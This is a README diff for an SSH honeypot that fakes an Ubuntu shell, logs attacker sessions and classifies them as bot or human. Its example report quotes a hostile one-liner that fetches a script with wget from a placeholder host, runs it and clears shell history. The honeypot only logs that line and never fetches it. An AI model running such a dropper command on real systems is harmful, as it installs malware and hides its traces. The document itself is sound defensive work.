@@ -1,3 +1,143 @@
+# mirage-of-code
+
+An SSH honeypot that serves an attacker a believable Ubuntu shell and, after the session,
+explains who the attacker was: **bot**, **human**, or **unknown**, with a reason for every
+rule (and an `llm_agent_candidate` flag).
+
+- **Shell:** an in-memory filesystem and a persona (hostname, kernel, users, nginx/MySQL/PHP)
+  measured on a real Ubuntu host. Static output comes first; a local LLM (Ollama) answers
+  only commands nothing else models, behind guardrails.
+- **Logs:** Cowrie-compatible JSONL events, with keystroke timing and exec channels kept apart.
+- **Report:** `mirage report` classifies a session offline from the log (mirage, Cowrie and the
+  CyberLab dataset format).
+
+Status: phase 1 is complete. The full design is in [`docs/SPEC.md`](docs/SPEC.md), written in Turkish.
+
+## Security warning
+
+**This is a honeypot: it invites attackers in.**
+- It binds to `127.0.0.1` by default. Leave it on localhost or an isolated lab network.
+- Do not expose it to the internet until every item under *"İnternete açmadan önce şart"* in
+  [`docs/BACKLOG.md`](docs/BACKLOG.md) is done: per-IP LLM budgets, a nesting limit for `| sh`,
+  log rotation and retention, deploy hardening, and per-IP connection limits.
+- Attacker input is never executed and never touches the real filesystem or network: `wget`
+  and `curl` URLs are only logged.
+- Run it as an unprivileged user.
+- Binding `0.0.0.0` needs `allow_non_loopback: true`. On Windows that exposes the honeypot to
+  the LAN, as it does in WSL mirrored mode.
+
+## Install
+
+You need Python 3.12 and [uv](https://docs.astral.sh/uv/). The steps are the same on Windows (PowerShell) and Linux:
+
+```sh
+git clone https://github.com/cyb3rkan/mirage-of-code.git
+cd mirage-of-code
+uv sync
+cp config.example.yaml config.yaml    # PowerShell: Copy-Item config.example.yaml config.yaml
+uv run mirage serve --check           # validate config and persona
+```
+
+`config.yaml` and `data/host_keys/` hold your own secrets and are git-ignored.
+
+For a Linux production install (liboqs for `sntrup761`, systemd), follow
+[`docs/deploy.md`](docs/deploy.md). [`docs/fingerprint.md`](docs/fingerprint.md) records how
+the server compares with a real OpenSSH host under `ssh-audit` and `nmap`.
+
+### Ollama (optional)
+
+With `llm.model: null` the LLM fallback is off: a known program the shell does not model
+prints nothing and exits 0 (and is logged as `pending`).
+To turn it on:
+
+```sh
+ollama pull qwen2.5-coder:3b
+```
+
+```yaml
+llm:
+  base_url: http://localhost:11434
+  model: qwen2.5-coder:3b
+  canary: <a random string>   # e.g. python -c "import secrets; print(secrets.token_urlsafe(16))"
+```
+
+The canary is a secret placed in the prompt. An answer that leaks it is blocked. Each session
+has a call budget, a token budget and a timeout, and the LLM runs one call at a time.
+Interpreters (`python`, `perl`…) and natural-language arguments never reach the model.
+
+## Run
+
+```sh
+uv run mirage serve                        # honeypot on 127.0.0.1:2222 (config.yaml)
+ssh -p 2222 root@127.0.0.1                 # try it (credentials in config.yaml)
+
+uv run mirage report --list                # recent sessions with their label
+uv run mirage report <session-id>          # explain one session (a unique prefix is enough)
+uv run mirage report <session-id> --json
+uv run mirage report --list --log cowrie.json.gz   # a Cowrie log works too
+
+uv run python scripts/bot_sim.py --password <password> --mode exec    # a test bot (paramiko)
+uv run python scripts/bot_sim.py --password <password> --mode shell
+
+uv run pytest -n auto                      # tests (no SSH client, no Ollama needed)
+```
+
+## Example report
+
+This report comes from a `bot_sim.py --mode exec` session. Addresses and the password were
+replaced with documentation values.
+
+```text
+Session c7cedbdb64fe  (mirage log, sensor mirage-01)
+  Source     198.51.100.23:62229 -> 192.0.2.10:2222
+  Time       2026-12-13 22:09:23 UTC, 0.0 s
+  Client     SSH-2.0-paramiko_5.1.0
+  Logins     root / 123456 accepted
+  Channel    #0 exec (no PTY): uname -a; nproc; cat /proc/cpuinfo | grep name | head -n 1
+  Channel    #1 exec (no PTY): cd /tmp || cd /var/tmp; wget -q http://203.0.113.50/bins/x86.sh -O .x; chmod +x .x; ./.x; rm -f .x; history -c
+
+Verdict: BOT  (bot 3 - human 0 (3 of 4 rules applicable))
+  R1 timing      bot    median gap between 2 command lines 0.01 s (< 1.5 s)
+  R2 keystrokes  n/a    no PTY: no keystroke data
+  R3 client      bot    SSH library client (paramiko)
+  R4 behaviour   bot    first line chains 5 commands, 0.00 s after login; exec without a PTY
+Flags: -
+
+Commands (2)
+  time       ch  route       exit  latency  input
+  +0.02s     0   vfs         0     0ms      uname -a; nproc; cat /proc/cpuinfo | grep name | head -n 1
+  +0.03s     1   builtin     0     0ms      cd /tmp || cd /var/tmp; wget -q http://203.0.113.50/bins/x86.sh -O .x; chmod +x .x; ./.x; rm -f .x; history -c
+
+Downloads (logged, never fetched) (1)
+  http://203.0.113.50/bins/x86.sh -> /tmp/.x
+```
+
+## Architecture
+
+```
+src/mirage/
+  ssh/        AsyncSSH server: auth policy, channels, PTY input (keystrokes, paste, Ctrl+C)
+  engine/     the fake shell: bashlex parsing, builtins, programs, in-memory VFS (PurePosixPath),
+              process/service model, LLM fallback (Ollama, prompt, output filter)
+  persona/    the single source of truth for the host (files, users, versions, error texts)
+  storage/    events.py: every event as Cowrie-compatible JSONL
+  analysis/   offline: log -> features -> rules R1-R4 -> verdict -> report
+  render.py   escapes every attacker-derived string shown to the operator
+```
+
+- `engine/` never imports `ssh/`, so the shell is tested without a network.
+- The LLM sits behind a `LLMBackend` protocol, and tests use a fake.
+- `analysis/` runs only on logs and never during a session.
+- All settings come from `config.yaml`, validated with pydantic.
+
+**Classifier rules**
+- **R1:** think time between command lines.
+- **R2:** keystroke pattern (whole lines vs. key by key, corrections, Tab, resizes).
+- **R3:** client library banner.
+- **R4:** behaviour: a payload chain right after login, exec without a PTY, steps that follow
+  earlier output, corrected typos.
+
+R1 and R3 were calibrated on two days of the CyberLab honeynet dataset (Zenodo 3687527, CC BY 4.0).
 
 ## License
 
